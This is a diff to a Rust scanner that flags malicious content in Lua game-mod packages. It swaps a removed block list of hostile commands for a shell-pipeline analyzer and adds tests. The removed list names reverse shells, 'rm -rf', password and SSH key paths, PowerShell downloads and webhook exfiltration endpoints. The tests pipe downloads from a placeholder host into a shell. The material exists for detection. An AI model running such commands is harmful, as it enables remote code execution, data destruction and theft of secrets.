@@ -6,6 +6,8 @@
 //! so comments, ordinary text, table keys, field names and local variables
 //! that merely share a library's name are not reported. Only Warning and
 //! Danger findings require confirmation; Info findings are advisory.
+mod shell;
+
 use crate::pack::PackFiles;
 use serde::{Deserialize, Serialize};
 use std::collections::HashSet;
@@ -93,14 +95,19 @@ impl ScanReport {
         {
             return;
         }
+        let finding = Finding {
+            severity,
+            category,
+            file: file.to_owned(),
+            line,
+            message,
+        };
         if self.findings.len() < 200 {
-            self.findings.push(Finding {
-                severity,
-                category,
-                file: file.to_owned(),
-                line,
-                message,
-            });
+            self.findings.push(finding);
+        } else if let Some(weaker) = self.findings.iter_mut().min_by_key(|f| f.severity)
+            && weaker.severity < severity
+        {
+            *weaker = finding;
         }
     }
     fn sort(&mut self) {
@@ -352,7 +359,8 @@ fn archive_magic(data: &[u8]) -> Option<&'static str> {
 enum Tok {
     Name(String),
     Keyword(&'static str),
-    Str(Vec<u8>, u32),
+    /// Decoded bytes, escape count, and whether this is a template fragment.
+    Str(Vec<u8>, u32, bool),
     Number(Option<i64>),
     Op(&'static str),
 }
@@ -424,7 +432,7 @@ impl<'a> Lexer<'a> {
                     let level = self.long_bracket_level().unwrap();
                     let text = self.long_string(level)?;
                     tokens.push(Token {
-                        tok: Tok::Str(text, 0),
+                        tok: Tok::Str(text, 0, false),
                         line,
                     });
                 }
@@ -432,7 +440,7 @@ impl<'a> Lexer<'a> {
                     let line = self.line;
                     let (text, escapes, opened) = self.quoted(c)?;
                     tokens.push(Token {
-                        tok: Tok::Str(text, escapes),
+                        tok: Tok::Str(text, escapes, opened),
                         line,
                     });
                     if opened {
@@ -455,7 +463,7 @@ impl<'a> Lexer<'a> {
                     let line = self.line;
                     let (text, escapes, opened) = self.quoted(b'`')?;
                     tokens.push(Token {
-                        tok: Tok::Str(text, escapes),
+                        tok: Tok::Str(text, escapes, true),
                         line,
                     });
                     if opened {
@@ -707,19 +715,11 @@ const SYSTEM_MODULES: &[(&str, &str)] = &[
     ("http.request", "web requests"),
 ];
 
-#[derive(Default)]
-struct Context {
-    os_exec: bool,
-    loader: bool,
-    payload: bool,
-}
-
 struct Analyzer<'r> {
     file: &'r str,
     report: &'r mut ScanReport,
     tokens: Vec<Token>,
     modules: &'r HashSet<String>,
-    context: Context,
 }
 
 fn scan_lua(name: &str, text: &str, modules: &HashSet<String>, report: &mut ScanReport) {
@@ -749,7 +749,6 @@ fn scan_lua(name: &str, text: &str, modules: &HashSet<String>, report: &mut Scan
         report,
         tokens,
         modules,
-        context: Context::default(),
     };
     analyzer.run();
     if text.lines().any(|line| line.len() > 4000) {
@@ -759,25 +758,6 @@ fn scan_lua(name: &str, text: &str, modules: &HashSet<String>, report: &mut Scan
             name,
             0,
             "has extremely long lines (minified or generated code)".into(),
-        );
-    }
-    let context = &analyzer.context;
-    if context.loader && context.payload {
-        analyzer.report.push(
-            Severity::Danger,
-            Category::Obfuscation,
-            name,
-            0,
-            "decodes data and runs it as code, a common way to hide malware".into(),
-        );
-    }
-    if context.os_exec && context.payload {
-        analyzer.report.push(
-            Severity::Danger,
-            Category::Obfuscation,
-            name,
-            0,
-            "combines system commands with an encoded payload".into(),
         );
     }
 }
@@ -797,7 +777,7 @@ impl Analyzer<'_> {
     }
     fn string_at(&self, index: usize) -> Option<&[u8]> {
         match self.tokens.get(index).map(|t| &t.tok) {
-            Some(Tok::Str(text, _)) => Some(text),
+            Some(Tok::Str(text, _, false)) => Some(text),
             _ => None,
         }
     }
@@ -948,23 +928,11 @@ impl Analyzer<'_> {
                         array_bytes &= value.is_some_and(|v| (0..=255).contains(&v));
                     }
                 }
-                Tok::Str(text, escapes) => {
+                Tok::Str(text, escapes, interpolated) => {
                     array_bytes = false;
                     self.check_string(text, *escapes, i);
-                    // `t["execute"](...)`: a system function selected by name.
-                    if i > 0
-                        && self.op_at(i - 1, "[")
-                        && self.op_at(i + 1, "]")
-                        && !self.op_at(i + 2, "=")
-                        && let Ok(member) = std::str::from_utf8(text)
-                        && SYSTEM_FUNCTIONS.contains(&member)
-                    {
-                        let line = self.line(i);
-                        self.warning(
-                            Category::SandboxEscape,
-                            line,
-                            &format!("selects the system function \"{member}\" by name"),
-                        );
+                    if !interpolated {
+                        self.check_command_string(i, text);
                     }
                 }
                 Tok::Name(name) => {
@@ -1039,7 +1007,6 @@ impl Analyzer<'_> {
                 let member = self.member(i);
                 match member.as_deref() {
                     Some("execute") => {
-                        self.context.os_exec = true;
                         self.danger(
                             Category::SystemCommand,
                             line,
@@ -1082,7 +1049,6 @@ impl Analyzer<'_> {
                 let member = self.member(i);
                 match member.as_deref() {
                     Some("popen") => {
-                        self.context.os_exec = true;
                         self.danger(
                             Category::SystemCommand,
                             line,
@@ -1202,14 +1168,17 @@ impl Analyzer<'_> {
                 ),
             },
             "load" | "loadstring" => {
-                self.context.loader = true;
-                self.warning(
-                    Category::DynamicCode,
-                    line,
-                    &format!(
-                        "builds and runs code at runtime ({name}), which the sandbox does not allow"
-                    ),
-                );
+                let message =
+                    format!("requests runtime code loading ({name}), which the sandbox blocks");
+                if self.invokes_loaded_chunk(i) {
+                    self.danger(
+                        Category::DynamicCode,
+                        line,
+                        &format!("immediately invokes a dynamically loaded chunk ({name})"),
+                    );
+                } else {
+                    self.warning(Category::DynamicCode, line, &message);
+                }
             }
             "loadfile" | "dofile" => self.danger(
                 Category::FileSystem,
@@ -1281,23 +1250,16 @@ impl Analyzer<'_> {
                 break;
             }
         }
-        if numbers >= 16 {
-            self.context.payload = true;
-            let line = self.line(i);
-            if numbers >= 64 {
-                self.warning(
-                    Category::Obfuscation,
-                    line,
-                    "assembles a long string from character codes",
-                );
-            }
+        if numbers >= 64 {
+            self.warning(
+                Category::Obfuscation,
+                self.line(i),
+                "assembles a long string from character codes",
+            );
         }
     }
 
     fn check_array(&mut self, run: usize, bytes: bool, i: usize) {
-        if run >= 256 && bytes {
-            self.context.payload = true;
-        }
         if run >= 1024 && bytes {
             let line = self.line(i);
             self.warning(
@@ -1311,7 +1273,6 @@ impl Analyzer<'_> {
     fn check_string(&mut self, text: &[u8], escapes: u32, i: usize) {
         let line = self.line(i);
         if text.starts_with(b"\x1bLJ") || text.starts_with(b"\x1bLua") {
-            self.context.payload = true;
             self.danger(
                 Category::DynamicCode,
                 line,
@@ -1320,7 +1281,6 @@ impl Analyzer<'_> {
             return;
         }
         if let Some(kind) = executable_magic(text) {
-            self.context.payload = true;
             self.danger(
                 Category::Executable,
                 line,
@@ -1329,26 +1289,72 @@ impl Analyzer<'_> {
             return;
         }
         if escapes >= 256 || (text.len() >= 64 && binary_ratio(text) > 0.3) {
-            self.context.payload = true;
             self.warning(
                 Category::BinaryBlob,
                 line,
                 "hides binary data inside a string",
             );
         }
-        if let Ok(text) = std::str::from_utf8(text) {
-            if long_encoded_run(text) {
-                self.context.payload = true;
-                self.warning(
-                    Category::Obfuscation,
-                    line,
-                    "contains a long encoded payload (base64 or hex)",
-                );
-            }
-            let report = &mut *self.report;
-            command_patterns(self.file, line, text, report, &mut self.context);
-            native_declarations(self.file, line, text, report);
+        if let Ok(text) = std::str::from_utf8(text)
+            && long_encoded_run(text)
+        {
+            self.warning(
+                Category::Obfuscation,
+                line,
+                "contains a long encoded payload (base64 or hex)",
+            );
         }
+    }
+
+    fn check_command_string(&mut self, index: usize, literal: &[u8]) {
+        // A prefix can look like a command until its suffix is attached.
+        if index > 0 && self.op_at(index - 1, "..") {
+            return;
+        }
+        let line = self.line(index);
+        let mut end = index;
+        let mut folded = Vec::new();
+        while self.op_at(end + 1, "..") {
+            let Some(next) = self.string_at(end + 2) else {
+                return;
+            };
+            if end == index {
+                if literal.len() > 8192 {
+                    return;
+                }
+                folded.extend_from_slice(literal);
+            }
+            if folded.len() + next.len() > 8192 {
+                return;
+            }
+            folded.extend_from_slice(next);
+            end += 2;
+        }
+        let bytes = if end == index { literal } else { &folded };
+        if let Ok(text) = std::str::from_utf8(bytes) {
+            command_patterns(self.file, line, text, self.report);
+        }
+    }
+
+    fn invokes_loaded_chunk(&self, call: usize) -> bool {
+        if self.string_at(call + 1).is_some() {
+            return self.op_at(call + 2, "(");
+        }
+        if !self.op_at(call + 1, "(") {
+            return false;
+        }
+        let mut depth = 1;
+        for index in call + 2..self.tokens.len().min(call + 514) {
+            if self.op_at(index, "(") {
+                depth += 1;
+            } else if self.op_at(index, ")") {
+                depth -= 1;
+                if depth == 0 {
+                    return self.op_at(index + 1, "(");
+                }
+            }
+        }
+        false
     }
 
     fn danger(&mut self, category: Category, line: u32, message: &str) {
@@ -1379,22 +1385,6 @@ impl Analyzer<'_> {
         );
     }
 }
-
-/// Library members that only exist to reach outside a sandbox.
-const SYSTEM_FUNCTIONS: &[&str] = &[
-    "execute",
-    "popen",
-    "loadlib",
-    "getenv",
-    "tmpname",
-    "sethook",
-    "getregistry",
-    "setupvalue",
-    "upvaluejoin",
-    "cdef",
-    "dofile",
-    "loadfile",
-];
 
 fn is_system_name(name: &str) -> bool {
     matches!(
@@ -1508,351 +1498,62 @@ fn scan_text_payloads(file: &str, text: &str, report: &mut ScanReport) {
     }
 }
 
-/// Shell and scripting commands, chosen to be specific: each pattern is
-/// something a game mod's text has no ordinary reason to contain.
-const COMMANDS: &[(&str, &str, Category)] = &[
-    // Windows
-    (
-        "cmd.exe",
-        "a Windows command prompt",
-        Category::SystemCommand,
-    ),
-    (
-        "cmd /c",
-        "a Windows command prompt",
-        Category::SystemCommand,
-    ),
-    (
-        "cmd /k",
-        "a Windows command prompt",
-        Category::SystemCommand,
-    ),
-    (
-        "powershell -",
-        "a PowerShell command",
-        Category::SystemCommand,
-    ),
-    (
-        "powershell.exe",
-        "a PowerShell command",
-        Category::SystemCommand,
-    ),
-    ("pwsh -", "a PowerShell command", Category::SystemCommand),
-    (
-        "-encodedcommand",
-        "an encoded PowerShell command",
-        Category::SystemCommand,
-    ),
-    (
-        "invoke-expression",
-        "PowerShell code execution",
-        Category::SystemCommand,
-    ),
-    (
-        "invoke-webrequest",
-        "a PowerShell download",
-        Category::Network,
-    ),
-    (
-        "downloadstring(",
-        "a PowerShell download",
-        Category::Network,
-    ),
-    ("downloadfile(", "a PowerShell download", Category::Network),
-    (
-        "start-process",
-        "a PowerShell process launch",
-        Category::SystemCommand,
-    ),
-    ("rundll32", "Windows DLL execution", Category::SystemCommand),
-    (
-        "regsvr32",
-        "Windows DLL registration",
-        Category::SystemCommand,
-    ),
-    (
-        "mshta",
-        "the Windows HTML application host",
-        Category::SystemCommand,
-    ),
-    (
-        "certutil -urlcache",
-        "a Windows download utility",
-        Category::Network,
-    ),
-    (
-        "bitsadmin /transfer",
-        "a Windows download utility",
-        Category::Network,
-    ),
-    (
-        "schtasks /create",
-        "a Windows scheduled task",
-        Category::SystemCommand,
-    ),
-    (
-        "reg add ",
-        "a Windows registry change",
-        Category::SystemCommand,
-    ),
-    (
-        "reg delete ",
-        "a Windows registry change",
-        Category::SystemCommand,
-    ),
-    (
-        "vssadmin delete",
-        "Windows backup deletion",
-        Category::FileSystem,
-    ),
-    (
-        "wmic process call create",
-        "a Windows process launch",
-        Category::SystemCommand,
-    ),
-    (
-        "\\currentversion\\run",
-        "a Windows startup entry",
-        Category::SystemCommand,
-    ),
-    (
-        "%appdata%",
-        "the Windows user data folder",
-        Category::FileSystem,
-    ),
-    (
-        "\\appdata\\roaming",
-        "the Windows user data folder",
-        Category::FileSystem,
-    ),
-    // macOS
-    (
-        "osascript",
-        "an AppleScript command",
-        Category::SystemCommand,
-    ),
-    (
-        "launchctl ",
-        "a macOS launch service command",
-        Category::SystemCommand,
-    ),
-    (
-        "/library/launchagents",
-        "a macOS startup agent",
-        Category::SystemCommand,
-    ),
-    (
-        "com.apple.quarantine",
-        "macOS download quarantine removal",
-        Category::SystemCommand,
-    ),
-    (
-        "security find-generic-password",
-        "macOS keychain access",
-        Category::FileSystem,
-    ),
-    // Linux and Unix
-    ("/bin/sh", "a Unix shell", Category::SystemCommand),
-    ("/bin/bash", "a Unix shell", Category::SystemCommand),
-    ("/bin/zsh", "a Unix shell", Category::SystemCommand),
-    (
-        "/usr/bin/env ",
-        "a Unix interpreter launch",
-        Category::SystemCommand,
-    ),
-    ("bash -c", "a Unix shell", Category::SystemCommand),
-    ("sh -c ", "a Unix shell", Category::SystemCommand),
-    ("zsh -c", "a Unix shell", Category::SystemCommand),
-    ("rm -rf", "recursive file deletion", Category::FileSystem),
-    ("rm -fr", "recursive file deletion", Category::FileSystem),
-    (
-        "chmod +x",
-        "a command that makes files executable",
-        Category::SystemCommand,
-    ),
-    (
-        "chmod 777",
-        "a file permission change",
-        Category::FileSystem,
-    ),
-    ("| sh", "a pipe into a shell", Category::SystemCommand),
-    ("| bash", "a pipe into a shell", Category::SystemCommand),
-    ("|sh", "a pipe into a shell", Category::SystemCommand),
-    ("|bash", "a pipe into a shell", Category::SystemCommand),
-    ("nc -e", "a reverse shell", Category::Network),
-    ("/dev/tcp/", "a reverse shell", Category::Network),
-    ("mkfifo", "a named shell pipe", Category::SystemCommand),
-    ("crontab ", "a scheduled command", Category::SystemCommand),
-    (
-        "systemctl ",
-        "a system service change",
-        Category::SystemCommand,
-    ),
-    (
-        "/etc/passwd",
-        "the system account file",
-        Category::FileSystem,
-    ),
-    (
-        "/etc/shadow",
-        "the system password file",
-        Category::FileSystem,
-    ),
-    ("~/.ssh", "an SSH key path", Category::FileSystem),
-    ("/.ssh/", "an SSH key path", Category::FileSystem),
-    ("base64 -d", "payload decoding", Category::Obfuscation),
-    ("base64 --decode", "payload decoding", Category::Obfuscation),
-    ("sudo ", "an administrator command", Category::SystemCommand),
-    ("ld_preload", "library injection", Category::NativeCode),
-    (
-        "dyld_insert_libraries",
-        "library injection",
-        Category::NativeCode,
-    ),
-    // Data theft
-    (
-        "discord.com/api/webhooks",
-        "a chat webhook often used for data theft",
-        Category::Network,
-    ),
-    (
-        "discordapp.com/api/webhooks",
-        "a chat webhook often used for data theft",
-        Category::Network,
-    ),
-    (
-        "api.telegram.org/bot",
-        "a chat bot API often used for data theft",
-        Category::Network,
-    ),
-    (
-        "pastebin.com/raw",
-        "a paste site download",
-        Category::Network,
-    ),
-];
-
-fn command_patterns(
-    file: &str,
-    line: u32,
-    text: &str,
-    report: &mut ScanReport,
-    context: &mut Context,
-) {
-    let lower = text.to_ascii_lowercase();
-    for (pattern, what, category) in COMMANDS {
-        if lower.contains(pattern) {
-            context.os_exec |= *category == Category::SystemCommand;
-            report.push(
-                Severity::Warning,
-                *category,
-                file,
-                line,
-                format!("contains {what} (\"{}\")", pattern.trim()),
-            );
-        }
+fn command_patterns(file: &str, line: u32, text: &str, report: &mut ScanReport) {
+    let evidence = shell::analyze(text);
+    if evidence.pipeline {
+        report.push(
+            Severity::Warning,
+            Category::SystemCommand,
+            file,
+            line,
+            "contains a pipeline that feeds a shell's standard input".into(),
+        );
     }
-    for scheme in ["curl ", "wget "] {
-        if let Some(at) = lower.find(scheme)
-            && lower[at..].contains("http")
+    if let Some((what, category)) = evidence.command {
+        report.push(
+            Severity::Warning,
+            category,
+            file,
+            line,
+            format!("contains {what}"),
+        );
+    }
+    if evidence.download {
+        report.push(
+            Severity::Warning,
+            Category::Network,
+            file,
+            line,
+            "contains a download command".into(),
+        );
+    }
+    // Match the authority and path together. A mention of the host name in
+    // documentation, or a similar host name, isn't a webhook URL.
+    for word in
+        text.split(|c: char| c.is_whitespace() || matches!(c, '\"' | '\'' | '<' | '>' | '(' | ')'))
+    {
+        let Some((host, path)) = word
+            .strip_prefix("https://")
+            .or_else(|| word.strip_prefix("http://"))
+            .and_then(|url| url.split_once('/'))
+        else {
+            continue;
+        };
+        if ((host.eq_ignore_ascii_case("discord.com")
+            || host.eq_ignore_ascii_case("discordapp.com"))
+            && path.starts_with("api/webhooks/"))
+            || (host.eq_ignore_ascii_case("api.telegram.org")
+                && path.starts_with("bot")
+                && path.contains('/'))
         {
             report.push(
                 Severity::Warning,
                 Category::Network,
                 file,
                 line,
-                format!("contains a download command (\"{}\")", scheme.trim()),
+                "contains a webhook or bot endpoint".into(),
             );
-        }
-    }
-    if (lower.contains("http://") || lower.contains("https://"))
-        && [
-            ".exe", ".dll", ".scr", ".ps1", ".bat", ".sh", ".dylib", ".so",
-        ]
-        .iter()
-        .any(|ext| {
-            lower
-                .split(|c: char| c.is_whitespace() || c == '"' || c == '\'')
-                .any(|word| word.starts_with("http") && word.ends_with(ext))
-        })
-    {
-        report.push(
-            Severity::Warning,
-            Category::Network,
-            file,
-            line,
-            "links to a downloadable program".into(),
-        );
-    }
-}
-
-/// C declarations of process, loader and memory APIs, as passed to ffi.cdef.
-fn native_declarations(file: &str, line: u32, text: &str, report: &mut ScanReport) {
-    let declaration = text.contains('(')
-        && text.contains(';')
-        && [
-            "int ", "void", "char", "const ", "long ", "size_t", "DWORD", "HANDLE", "BOOL",
-        ]
-        .iter()
-        .any(|t| text.contains(t));
-    if !declaration {
-        return;
-    }
-    const APIS: &[&str] = &[
-        "system",
-        "popen",
-        "execv",
-        "execve",
-        "execvp",
-        "execl",
-        "fork",
-        "posix_spawn",
-        "dlopen",
-        "dlsym",
-        "mprotect",
-        "mmap",
-        "ptrace",
-        "CreateProcessA",
-        "CreateProcessW",
-        "ShellExecuteA",
-        "ShellExecuteW",
-        "ShellExecuteExA",
-        "ShellExecuteExW",
-        "WinExec",
-        "LoadLibraryA",
-        "LoadLibraryW",
-        "LoadLibraryExA",
-        "LoadLibraryExW",
-        "GetProcAddress",
-        "VirtualAlloc",
-        "VirtualAllocEx",
-        "VirtualProtect",
-        "WriteProcessMemory",
-        "CreateRemoteThread",
-        "URLDownloadToFileA",
-        "URLDownloadToFileW",
-        "InternetOpenA",
-        "InternetOpenW",
-        "socket",
-        "connect",
-    ];
-    for api in APIS {
-        let mut search = text;
-        while let Some(at) = search.find(api) {
-            let before = search[..at].chars().next_back();
-            let after = search[at + api.len()..].trim_start().chars().next();
-            let word_start = before.is_none_or(|c| !(c.is_ascii_alphanumeric() || c == '_'));
-            if word_start && after == Some('(') {
-                report.push(
-                    Severity::Danger,
-                    Category::NativeCode,
-                    file,
-                    line,
-                    format!("declares the native function {api}()"),
-                );
-                break;
-            }
-            search = &search[at + api.len()..];
+            break;
         }
     }
 }
@@ -1998,6 +1699,81 @@ mod tests {
         let escaped = format!("local s = \"{}\"", "\\x90".repeat(300));
         assert_eq!(verdict(&escaped).0, Verdict::Review);
         assert_eq!(verdict("local s = '\\27LJ\\2'").0, Verdict::Dangerous);
+    }
+
+    #[test]
+    fn command_review_tracks_pipelines_instead_of_matching_pipe_text() {
+        let examples = [
+            ("HP | shield", false),
+            ("Type A|sh or B|bashful", false),
+            ("| sh", false),
+            ("echo \"scores | sh\"", false),
+            ("echo score \\| sh", false),
+            ("echo score # | sh", false),
+            ("echo score || sh", false),
+            ("echo score | shuffle", false),
+            ("echo score | sh file.lua", false),
+            ("echo score > scores.txt | sh", false),
+            ("echo score | sh < notes.txt", false),
+            (
+                "curl -o output.txt https://example.invalid/text | sh",
+                false,
+            ),
+            ("printf '%s' 'sample'|sh", true),
+            ("curl https://example.invalid/text | /bin/sh -s", true),
+            ("curl https://example.invalid/text |\n env bash -s", true),
+            ("cat commands.txt | tr -d x | sh", true),
+            ("echo score 2> log.txt | sh", true),
+        ];
+        for (value, expected) in examples {
+            let source = format!("local label = [==[{value}]==]");
+            let (_, report) = verdict(&source);
+            assert_eq!(
+                report
+                    .findings
+                    .iter()
+                    .any(|f| f.message.contains("standard input")),
+                expected,
+                "{value}: {report:?}",
+            );
+        }
+        for harmless in [
+            "type Style = 'pill' | 'shadow'",
+            "tankyard.hud('status', {text = 'Team | shield'})",
+            "local caption = 'echo text | sh' .. 'ield'",
+            "local caption = `echo text | sh{suffix}`",
+            "local commands = { execute = function() end }; commands['execute']()",
+            "local caption = 'C example: int system(const char *arg);'",
+            "local url = 'https://example.invalid/docs/discord.com/api/webhooks/help'",
+        ] {
+            assert_eq!(verdict(harmless).0, Verdict::Clean, "{harmless}");
+        }
+        assert_ne!(
+            verdict("local value = 'echo test | ' .. 'sh'").0,
+            Verdict::Clean
+        );
+    }
+
+    #[test]
+    fn later_danger_is_kept_when_the_report_fills_with_notes() {
+        let mut report = ScanReport::default();
+        for i in 0..250 {
+            report.push(
+                Severity::Info,
+                Category::Compatibility,
+                "a.lua",
+                1,
+                i.to_string(),
+            );
+        }
+        scan_file(
+            "z.lua",
+            b"os.execute('echo ok')",
+            &HashSet::new(),
+            &mut report,
+        );
+        assert_eq!(report.verdict(), Verdict::Dangerous);
+        assert_eq!(report.findings.len(), 200);
     }
 
     #[test]
